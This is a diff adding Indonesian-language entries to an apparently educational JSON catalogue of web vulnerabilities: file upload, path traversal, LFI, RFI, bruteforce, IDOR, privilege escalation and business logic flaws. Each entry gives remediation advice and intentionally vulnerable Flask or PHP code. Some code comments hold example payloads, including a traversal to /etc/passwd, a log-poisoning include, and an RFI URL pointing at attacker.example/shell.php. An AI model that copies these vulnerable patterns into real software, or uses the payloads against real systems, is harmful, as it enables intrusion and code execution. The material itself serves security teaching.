@@ -256,5 +256,181 @@
         "url": "https://cheatsheetseries.owasp.org/cheatsheets/Server_Side_Request_Forgery_Prevention_Cheat_Sheet.html"
       }
     ]
+  },
+  "fileUpload": {
+    "title": "Unrestricted File Upload",
+    "description": "Unrestricted File Upload terjadi ketika sebuah aplikasi mengizinkan pengguna mengunggah file tanpa memvalidasi jenis, isi, atau tujuan penyimpanannya dengan benar. Kalau validasi itu tidak ada atau cuma mengandalkan nama file/ekstensi yang dikirim oleh klien, penyerang bisa mengunggah script sisi server (misalnya file `.php`, `.asp`, `.aspx`, atau `.jsp`) ke lokasi yang beneran dieksekusi oleh web server, lalu mengakses file itu langsung buat menjalankan kode apa pun — mengubah fitur sederhana seperti \"unggah foto profil\" jadi primitif remote code execution penuh.",
+    "exampleImpact": "Hasil paling klasik adalah web shell: penyerang mengunggah script yang menerima perintah lewat parameter URL atau body POST, lalu membuka script itu di browser dan mendapat antarmuka perintah interaktif ke server — setara kompromi penuh. Bahkan kalau file yang diunggah tidak bisa langsung dieksekusi, unrestricted upload tetap bisa disalahgunakan buat stored XSS (mengunggah file HTML/SVG berisi script yang nanti ditampilkan ke pengguna lain), menghabiskan ruang disk lewat file berukuran besar, atau menimpa file yang sudah ada kalau nama filenya tidak di-randomize.",
+    "recommendation": "Validasi jenis file pakai allowlist yang dicek terhadap isi file yang sesungguhnya (magic bytes / MIME sniffing), jangan cuma mengandalkan ekstensi atau header Content-Type yang dikirim klien. Simpan file yang diunggah di luar web root, atau di lokasi yang secara eksplisit dikonfigurasi agar web server tidak pernah mengeksekusi script di situ (misalnya lewat layanan object storage terpisah, atau konfigurasi nginx yang menonaktifkan eksekusi script). Ganti nama file yang diunggah jadi nama acak supaya penyerang tidak bisa mengontrol path tujuannya, terapkan batas ukuran file maksimum, dan pertimbangkan pemindaian antivirus/inspeksi konten sebelum file itu bisa diakses pengguna lain.",
+    "exampleVulnerableCode": "# Flask — file disimpan dengan nama aslinya langsung ke direktori yang\n# disajikan secara statis oleh web server, tanpa pengecekan jenis sama sekali\n@app.route('/upload', methods=['POST'])\ndef upload():\n    f = request.files['file']\n    f.save(os.path.join('static/uploads', f.filename))  # misal shell.php\n    return 'Uploaded!'",
+    "realWorldIllustration": "Unrestricted file upload adalah salah satu vektor initial-access paling umum yang ditemukan di pentest maupun laporan bug bounty dunia nyata — banyak kerentanan CMS dan plugin (plugin WordPress jadi pelaku yang sering muncul) berujung dari fitur avatar, media, atau import yang menerima ekstensi file apa saja, membuat penyerang bisa menaruh web shell dan pivot ke kompromi server penuh dari situ. Kerentanan ini terus muncul dalam panduan OWASP justru karena \"izinkan pengguna mengunggah file\" adalah permintaan fitur yang sangat umum, sehingga validasinya gampang salah atau terlewat sama sekali.",
+    "references": [
+      {
+        "label": "OWASP — Unrestricted File Upload",
+        "url": "https://owasp.org/www-community/vulnerabilities/Unrestricted_File_Upload"
+      },
+      {
+        "label": "OWASP WSTG — Testing Upload of Malicious Files",
+        "url": "https://owasp.org/www-project-web-security-testing-guide/latest/4-Web_Application_Security_Testing/10-Business_Logic_Testing/09-Test_Upload_of_Malicious_Files"
+      },
+      {
+        "label": "OWASP File Upload Cheat Sheet",
+        "url": "https://cheatsheetseries.owasp.org/cheatsheets/File_Upload_Cheat_Sheet.html"
+      }
+    ]
+  },
+  "pathTraversal": {
+    "title": "Path Traversal",
+    "description": "Path Traversal (juga disebut Directory Traversal) terjadi ketika input pengguna dipakai buat menyusun path filesystem tanpa divalidasi atau dinormalisasi dengan benar dulu. Dengan menyisipkan urutan karakter seperti `../` (atau padanan hasil encoding URL/khusus OS-nya), penyerang bisa keluar dari direktori yang seharusnya membatasi akses aplikasi dan menjangkau file lain di mana pun di filesystem server — apa pun yang boleh dibaca (atau, pada skenario tulis, ditimpa) oleh proses aplikasi tersebut.",
+    "exampleImpact": "Path traversal yang berhasil bisa membocorkan file konfigurasi berisi kredensial database atau API key, source code aplikasi, file milik pengguna lain, atau file sistem seperti `/etc/passwd`. Kalau traversal-nya terjadi di jalur tulis, bukan jalur baca (misalnya fitur export file atau restore backup), ini bisa dipakai buat menimpa total file aplikasi, yang sering berujung sampai ke remote code execution.",
+    "recommendation": "Sebisa mungkin hindari memakai input pengguna buat menyusun path filesystem sama sekali — petakan identifier yang dilihat pengguna (ID, slug) ke path file lewat tabel lookup tetap di sisi server, bukan menerima path mentah. Kalau path memang harus diterima, kanonikalisasi dulu (selesaikan `..` dan symlink) dan pastikan path absolut hasilnya tetap berada di dalam direktori dasar yang dimaksud sebelum dipakai — tolak request-nya kalau tidak. Jalankan aplikasi dengan user filesystem yang punya hak akses seminimal mungkin, supaya walau traversal berhasil, jangkauannya tetap terbatas.",
+    "exampleVulnerableCode": "# Flask — parameter nama file digabung langsung ke direktori dasar tanpa\n# pengecekan apakah hasilnya tetap berada di dalam direktori itu\n@app.route('/download')\ndef download():\n    filename = request.args.get('file')\n    path = os.path.join('/var/app/uploads', filename)  # file=../../etc/passwd\n    return send_file(path)",
+    "realWorldIllustration": "Path traversal berulang kali muncul sebagai akar masalah di balik CVE bersevirity tinggi pada software yang banyak dipakai — termasuk CVE-2021-41773/CVE-2021-42013 di Apache HTTP Server, yang membiarkan penyerang membaca file sembarang (dan pada beberapa konfigurasi, menjalankan kode) lewat pengecekan normalisasi path yang cacat, serta berbagai kerentanan plugin CMS/file-manager yang membiarkan pengguna tak terautentikasi membaca source code dan file konfigurasi cukup dengan mengubah parameter `file=` atau `path=`.",
+    "references": [
+      {
+        "label": "OWASP — Path Traversal",
+        "url": "https://owasp.org/www-community/attacks/Path_Traversal"
+      },
+      {
+        "label": "OWASP WSTG — Testing Directory Traversal File Include",
+        "url": "https://owasp.org/www-project-web-security-testing-guide/latest/4-Web_Application_Security_Testing/05-Authorization_Testing/01-Testing_Directory_Traversal_File_Include"
+      },
+      {
+        "label": "PortSwigger — Directory Traversal",
+        "url": "https://portswigger.net/web-security/file-path-traversal"
+      }
+    ]
+  },
+  "lfi": {
+    "title": "Local File Inclusion (LFI)",
+    "description": "Local File Inclusion terjadi ketika sebuah aplikasi secara dinamis meng-include (dan yang terpenting, mengeksekusi) file lokal yang path-nya dipengaruhi input pengguna — pola yang sangat umum ditemukan di aplikasi PHP yang melakukan sesuatu semacam `include($_GET['page'] . '.php')` buat mengimplementasikan templating sederhana atau halaman multi-bahasa. Selain kebocoran file bergaya path-traversal yang memungkinkan ini dengan sendirinya, LFI berbahaya khususnya karena isi file yang di-include benar-benar *dieksekusi* oleh scripting engine server, bukan cuma ditampilkan.",
+    "exampleImpact": "Paling minim, LFI membocorkan file lokal persis seperti path traversal — source code, konfigurasi, kredensial. Dampak yang lebih parah adalah eskalasi ke remote code execution penuh: kalau penyerang bisa memasukkan konten yang mereka kontrol ke file apa pun di disk (foto profil yang diunggah, log akses/error web server yang \"diracuni\" lewat User-Agent atau baris request yang dirancang khusus, file sesi PHP, atau lewat wrapper stream seperti `php://filter` dan `php://input`), meng-include file itu bikin server mengeksekusinya sebagai kode.",
+    "recommendation": "Jangan pernah mengoper input pengguna langsung ke fungsi file inclusion. Gunakan allowlist tetap yang memetakan key pendek dan tervalidasi (misalnya `page=about`) ke path file hardcoded di sisi server, dan tolak apa pun yang tidak ada di daftar itu. Nonaktifkan pengaturan bahasa berbahaya yang memperluas permukaan serangan ini (`allow_url_include` di PHP), dan pastikan proses web server tidak bisa menulis ke direktori mana pun yang juga disajikan/di-include darinya — ini menutup sebagian besar rantai log/session-poisoning menuju RCE.",
+    "exampleVulnerableCode": "# PHP — parameter page digabung langsung ke path include\n<?php\n  $page = $_GET['page'];\n  include($page . '.php');  // page=../../../var/log/apache2/access.log%00\n?>",
+    "realWorldIllustration": "Rantai LFI-ke-RCE lewat log poisoning jadi teknik andalan di dunia CTF dan pentest PHP sepanjang tahun 2000-an hingga 2010-an, dan variasinya masih muncul di aplikasi nyata sampai sekarang: penyerang menyisipkan payload PHP kecil ke header request yang akhirnya tercatat di file log web server, lalu memanfaatkan LFI buat meng-include log itu, sehingga payload yang disisipkan tereksekusi. LFI tetap cukup umum di aplikasi PHP lawas sehingga jadi item checklist standar di panduan testing OWASP.",
+    "references": [
+      {
+        "label": "OWASP WSTG — Testing Directory Traversal File Include",
+        "url": "https://owasp.org/www-project-web-security-testing-guide/latest/4-Web_Application_Security_Testing/05-Authorization_Testing/01-Testing_Directory_Traversal_File_Include"
+      },
+      {
+        "label": "PortSwigger — File Path Traversal",
+        "url": "https://portswigger.net/web-security/file-path-traversal"
+      },
+      {
+        "label": "OWASP Top 10 — A03:2021 Injection",
+        "url": "https://owasp.org/Top10/A03_2021-Injection/"
+      }
+    ]
+  },
+  "rfi": {
+    "title": "Remote File Inclusion (RFI)",
+    "description": "Remote File Inclusion adalah varian yang lebih parah dari Local File Inclusion, di mana pola include yang tidak aman yang sama menerima URL penuh, bukan cuma path lokal. Kalau runtime bahasanya dikonfigurasi untuk mengizinkan itu (misalnya PHP dengan `allow_url_include` aktif), aplikasi akan mengambil dan mengeksekusi file yang di-hosting di server milik penyerang secara langsung — penyerang tidak perlu mencari cara menyelundupkan payload ke filesystem lokal dulu, mereka cukup mengarahkan parameter yang rentan ke web server mereka sendiri.",
+    "exampleImpact": "RFI berujung ke remote code execution langsung dan seketika: penyerang menaruh script berbahaya di infrastruktur yang mereka kontrol, mengarahkan pemanggilan `include()`/`require()` yang rentan ke situ lewat URL, dan server yang rentan men-download serta mengeksekusi script itu seolah-olah kode miliknya sendiri — tidak perlu log poisoning, trik session, atau fitur upload file lebih dulu, beda dari kebanyakan jalur LFI-ke-RCE.",
+    "recommendation": "Nonaktifkan remote file inclusion di level bahasa (`allow_url_include` PHP, dan umumnya `allow_url_fopen`, seharusnya dimatikan di produksi) supaya URL tidak akan pernah bisa diperlakukan sebagai target include lokal sama sekali. Sama seperti LFI, jangan pernah mengoper input pengguna ke pemanggilan include/require sama sekali — gunakan allowlist di sisi server yang memetakan key tervalidasi ke path file lokal yang tetap.",
+    "exampleVulnerableCode": "# PHP dengan allow_url_include aktif — parameter page bisa berupa URL penuh\n<?php\n  $page = $_GET['page'];\n  include($page);  // page=http://attacker.example/shell.php\n?>",
+    "realWorldIllustration": "RFI banyak dieksploitasi lewat worm dan botnet otomatis sepanjang pertengahan hingga akhir 2000-an, yang men-scan web secara massal buat mencari aplikasi PHP dengan parameter semacam `?page=` atau `?module=` dan pemanggilan `include()` yang terekspos ke internet, lalu memakainya buat menarik dan mengeksekusi shell dari host milik penyerang secara massal. PHP modern kini mengaktifkan `allow_url_include` sebagai nonaktif secara default justru karena betapa konsisten dan parahnya pola ini dieksploitasi, tapi risikonya tetap relevan di mana pun konfigurasi lawas atau bahasa sisi server lain mengimplementasikan pola include yang menerima URL serupa.",
+    "references": [
+      {
+        "label": "OWASP WSTG — Testing Directory Traversal File Include",
+        "url": "https://owasp.org/www-project-web-security-testing-guide/latest/4-Web_Application_Security_Testing/05-Authorization_Testing/01-Testing_Directory_Traversal_File_Include"
+      },
+      {
+        "label": "PortSwigger — File Path Traversal",
+        "url": "https://portswigger.net/web-security/file-path-traversal"
+      },
+      {
+        "label": "OWASP Top 10 — A03:2021 Injection",
+        "url": "https://owasp.org/Top10/A03_2021-Injection/"
+      }
+    ]
+  },
+  "bruteforce": {
+    "title": "Bruteforce",
+    "description": "Bruteforce adalah teknik menebak kredensial, token, atau rahasia lain secara sistematis dengan mencoba banyak nilai berurutan, mengandalkan target yang tidak memberi batasan berarti terhadap berapa kali penyerang boleh mencoba. Cakupannya mulai dari serangan dictionary/credential-stuffing mentah terhadap form login, sampai menebak OTP numerik pendek, token reset password, atau API key — apa pun yang bisa dikirim penyerang berulang kali tanpa diperlambat atau diblokir.",
+    "exampleImpact": "Bruteforce yang berhasil langsung berujung ke pengambilalihan akun — untuk form login, itu berarti penyerang dapat sesi valid sebagai korban; untuk alur reset password atau OTP, ini bisa berarti akun sepenuhnya dikuasai tanpa pernah tahu password aslinya sama sekali. Dalam skala besar, bot credential-stuffing memakai ulang pasangan username/password yang bocor dari kebocoran data yang sama sekali tidak berhubungan, terhadap banyak layanan lain sekaligus, karena banyak pengguna memakai ulang password yang sama.",
+    "recommendation": "Beri rate limit dan penundaan progresif pada percobaan otentikasi per akun maupun per IP, kunci atau tantang akun (CAPTCHA/step-up MFA) setelah beberapa kali gagal berturut-turut, dan pakai pesan error generik yang tidak membocorkan apakah username atau password yang salah. Wajibkan multi-factor authentication supaya password yang berhasil ditebak saja tidak cukup, dan buat token sensitif (OTP, link reset password) acak secara kriptografis dengan masa berlaku pendek, bukan pendek dan mudah ditebak.",
+    "exampleVulnerableCode": "# Flask — tanpa rate limiting, tanpa lockout, dan pesan error membocorkan field mana yang salah\n@app.route('/login', methods=['POST'])\ndef login():\n    user = db.get_user(request.form['username'])\n    if user is None:\n        return 'Unknown username', 401\n    if user.password != request.form['password']:\n        return 'Wrong password', 401\n    return log_in(user)",
+    "realWorldIllustration": "Kampanye credential-stuffing memakai database kebocoran data adalah salah satu penyebab paling umum pengambilalihan akun yang dilaporkan platform besar, justru karena banyak pengguna memakai ulang password lintas layanan. Bruteforce terhadap alur OTP atau reset password yang lemah juga berulang kali terbukti berhasil terhadap aplikasi nyata yang cuma memberi rate limit pada login, tapi lupa menerapkan batasan yang sama ke endpoint \"lupa password\" atau verifikasi dua faktor.",
+    "references": [
+      {
+        "label": "OWASP WSTG — Testing for Weak Lock Out Mechanism",
+        "url": "https://owasp.org/www-project-web-security-testing-guide/latest/4-Web_Application_Security_Testing/04-Authentication_Testing/03-Testing_for_Weak_Lock_Out_Mechanism"
+      },
+      {
+        "label": "OWASP Top 10 — A07:2021 Identification and Authentication Failures",
+        "url": "https://owasp.org/Top10/A07_2021-Identification_and_Authentication_Failures/"
+      },
+      {
+        "label": "PortSwigger — Authentication Vulnerabilities",
+        "url": "https://portswigger.net/web-security/authentication"
+      }
+    ]
+  },
+  "idor": {
+    "title": "Insecure Direct Object Reference (IDOR)",
+    "description": "IDOR terjadi ketika aplikasi mengekspos referensi langsung ke objek internal — ID database, nama file, nomor pesanan — di URL atau parameter request, lalu menyajikan atau mengubah objek itu semata-mata berdasarkan referensinya berbentuk valid, tanpa mengecek apakah pengguna yang sedang login benar-benar berhak mengaksesnya. Aplikasi pada dasarnya percaya pengguna cuma akan mengirim ID miliknya sendiri, alih-alih memastikan itu secara eksplisit di sisi server.",
+    "exampleImpact": "Penyerang yang login sebagai pengguna biasa mana pun bisa membaca, mengubah, atau menghapus data milik pengguna lain hanya dengan mengganti ID di request — invoice, sertifikat, pesan pribadi, atau pengaturan akun milik orang lain — sepenuhnya dalam sesi valid miliknya sendiri, tanpa perlu mencuri kredensial siapa pun lebih dulu.",
+    "recommendation": "Terapkan pengecekan otorisasi di level objek pada setiap request yang membaca atau menulis resource tertentu: ambil resource-nya, lalu cek secara eksplisit bahwa itu memang milik (atau diizinkan buat) pengguna yang meminta, sebelum mengembalikan atau mengubahnya. Jangan mengandalkan ID yang sulit ditebak (ID yang kelihatan acak bukan pengganti pengecekan otorisasi) dan jangan berasumsi menyembunyikan link di UI itu cukup, karena request langsung apa pun melewati UI sepenuhnya.",
+    "exampleVulnerableCode": "# Flask — mengembalikan invoice apa pun berdasarkan ID tanpa pengecekan kepemilikan sama sekali\n@app.route('/invoices/<int:invoice_id>')\n@login_required\ndef view_invoice(invoice_id):\n    invoice = db.get_invoice(invoice_id)  # tidak pernah cek invoice.user_id == current_user.id\n    return render_template('invoice.html', invoice=invoice)",
+    "realWorldIllustration": "IDOR konsisten jadi salah satu kelas kerentanan yang paling sering dilaporkan di program bug bounty, justru karena mudah muncul (cuma satu baris pengecekan kepemilikan yang hilang) dan mudah ditemukan (ganti satu angka di URL, lihat apa yang muncul). Ini cukup signifikan sampai jadi entri teratas tersendiri — Broken Object Level Authorization — di OWASP API Security Top 10, mencerminkan betapa seringnya API secara khusus melewatkan pengecekan ini di endpoint yang menerima ID resource secara langsung.",
+    "references": [
+      {
+        "label": "OWASP Top 10 — A01:2021 Broken Access Control",
+        "url": "https://owasp.org/Top10/A01_2021-Broken_Access_Control/"
+      },
+      {
+        "label": "OWASP API Security Top 10 — API1:2023 Broken Object Level Authorization",
+        "url": "https://owasp.org/API-Security/editions/2023/en/0xa1-broken-object-level-authorization/"
+      },
+      {
+        "label": "PortSwigger — Insecure Direct Object References (IDOR)",
+        "url": "https://portswigger.net/web-security/access-control/idor"
+      }
+    ]
+  },
+  "privilegeEscalation": {
+    "title": "Privilege Escalation",
+    "description": "Privilege escalation terjadi ketika pengguna mendapat akses atau kemampuan di luar yang dimaksudkan aplikasi buat akunnya — baik secara vertikal (pengguna biasa mendapat akses level admin) maupun horizontal (pengguna mengakses data atau aksi milik akun lain di level yang sama, yang tumpang tindih dengan IDOR tapi juga bisa melibatkan mengutak-atik nilai role/permission, bukan cuma ID objek). Ini biasanya terjadi ketika server mempercayai nilai yang dikirim klien — field form tersembunyi, klaim JWT, parameter request — buat menentukan apa yang boleh dilakukan pengguna, alih-alih menurunkannya dari state sesi di sisi server.",
+    "exampleImpact": "Pengguna biasa bisa mendapat kendali administratif penuh atas aplikasi — membuat/menghapus akun lain, mengakses data khusus admin, atau mengubah konfigurasi seluruh situs — tanpa pernah punya kredensial admin yang valid, cukup dengan mengubah nilai yang sebenarnya tidak pernah seharusnya dipercaya buat diatur oleh klien.",
+    "recommendation": "Jangan pernah biarkan klien menentukan level privilege-nya sendiri: turunkan role/permission pengguna yang sedang login secara ketat dari state sesi atau database di sisi server pada setiap request, dan cek ulang otorisasi di setiap titik aksi sensitif (bukan cuma sekali saat login, dan bukan cuma dengan menyembunyikan tombol di UI). Terapkan prinsip least privilege secara default, dan perlakukan field apa pun yang dikirim klien yang terlihat seperti role, permission, atau harga sebagai input tidak tepercaya yang butuh validasi di sisi server terhadap model otorisasi sesungguhnya.",
+    "exampleVulnerableCode": "# Flask — mempercayai field 'role' yang dikirim klien saat update profil\n@app.route('/profile', methods=['POST'])\n@login_required\ndef update_profile():\n    current_user.role = request.form.get('role', current_user.role)  # penyerang kirim role=admin\n    db.session.commit()\n    return redirect('/dashboard')",
+    "realWorldIllustration": "Privilege escalation lewat klaim JWT yang dimanipulasi atau parameter role tersembunyi berulang kali ditemukan di berbagai aplikasi dan API nyata selama asesmen keamanan, sering di panel admin yang ditambahkan ke sistem pengguna yang sudah ada belakangan di masa pengembangan, di mana logika pengecekan sesi/role yang sama tidak diterapkan secara konsisten ke setiap endpoint khusus admin yang baru.",
+    "references": [
+      {
+        "label": "OWASP Top 10 — A01:2021 Broken Access Control",
+        "url": "https://owasp.org/Top10/A01_2021-Broken_Access_Control/"
+      },
+      {
+        "label": "OWASP WSTG — Testing for Privilege Escalation",
+        "url": "https://owasp.org/www-project-web-security-testing-guide/latest/4-Web_Application_Security_Testing/05-Authorization_Testing/05-Testing_for_Privilege_Escalation"
+      },
+      {
+        "label": "PortSwigger — Access Control Vulnerabilities",
+        "url": "https://portswigger.net/web-security/access-control"
+      }
+    ]
+  },
+  "businessLogicFlaws": {
+    "title": "Business Logic Flaws",
+    "description": "Business logic flaws adalah kerentanan yang muncul bukan dari bug injeksi teknis, tapi dari asumsi keliru yang tertanam di dalam alur kerja atau aturan aplikasi itu sendiri — kodenya berjalan persis seperti yang ditulis, tapi apa yang diizinkan tertulis itu tidak cocok dengan maksud bisnis sebenarnya. Contohnya kuantitas negatif di keranjang belanja yang menghasilkan total negatif, kupon diskon yang bisa dipakai lebih dari sekali, checkout multi-langkah yang bisa dilanjutkan dari langkah selanjutnya buat melewati validasi di langkah sebelumnya, atau aksi \"tukar sekali\" tanpa proteksi terhadap dipicu dua kali secara paralel.",
+    "exampleImpact": "Dampaknya sangat spesifik tergantung apa yang dikontrol logika yang cacat itu, tapi umumnya mencakup kerugian finansial (mendapatkan barang gratis atau di bawah harga modal, membelanjakan ulang poin loyalti atau saldo toko dua kali), melewati paywall atau tahap persetujuan sepenuhnya, atau memesan/booking ganda resource terbatas melebihi yang seharusnya mungkin.",
+    "recommendation": "Validasi setiap aturan bisnis di sisi server, pada setiap langkah, terlepas dari apa yang sudah diterapkan UI di sisi klien — kuantitas, harga, dan total harus dihitung ulang dari data tepercaya di sisi server, bukan diterima apa adanya dari klien. Gunakan transaksi atomik atau idempotency key buat aksi apa pun yang harus \"tepat sekali\" (penukaran, pembayaran, pengurangan stok) supaya request yang berjalan bersamaan tidak bisa dua-duanya berhasil, dan lakukan threat-model terhadap alur kerjanya sendiri (apa yang terjadi kalau satu langkah dilewati, diulang, atau dijalankan di luar urutan?), bukan cuma terhadap field input satu-satu.",
+    "exampleVulnerableCode": "# Flask — mempercayai harga dan kuantitas yang dikirim klien alih-alih menghitung ulang dari katalog\n@app.route('/checkout', methods=['POST'])\ndef checkout():\n    total = float(request.form['price']) * int(request.form['quantity'])  # keduanya dikontrol penyerang\n    charge_card(current_user, total)\n    return 'Order placed'",
+    "realWorldIllustration": "Manipulasi harga dan penyalahgunaan penumpukan kupon terhadap checkout e-commerce, serta eksploitasi race condition terhadap sistem \"tukar reward ini tepat sekali\" atau booking/reservasi, adalah temuan yang berulang kali muncul di laporan bug bounty dunia nyata — nyaris tidak pernah melibatkan payload yang disuntikkan sama sekali, cuma request yang dikirim dalam urutan atau kombinasi yang tidak pernah dibayangkan developernya.",
+    "references": [
+      {
+        "label": "OWASP WSTG — Business Logic Testing",
+        "url": "https://owasp.org/www-project-web-security-testing-guide/latest/4-Web_Application_Security_Testing/10-Business_Logic_Testing/README"
+      },
+      {
+        "label": "OWASP Top 10 — A04:2021 Insecure Design",
+        "url": "https://owasp.org/Top10/A04_2021-Insecure_Design/"
+      },
+      {
+        "label": "PortSwigger — Business Logic Vulnerabilities",
+        "url": "https://portswigger.net/web-security/logic-flaws"
+      }
+    ]
   }
 }
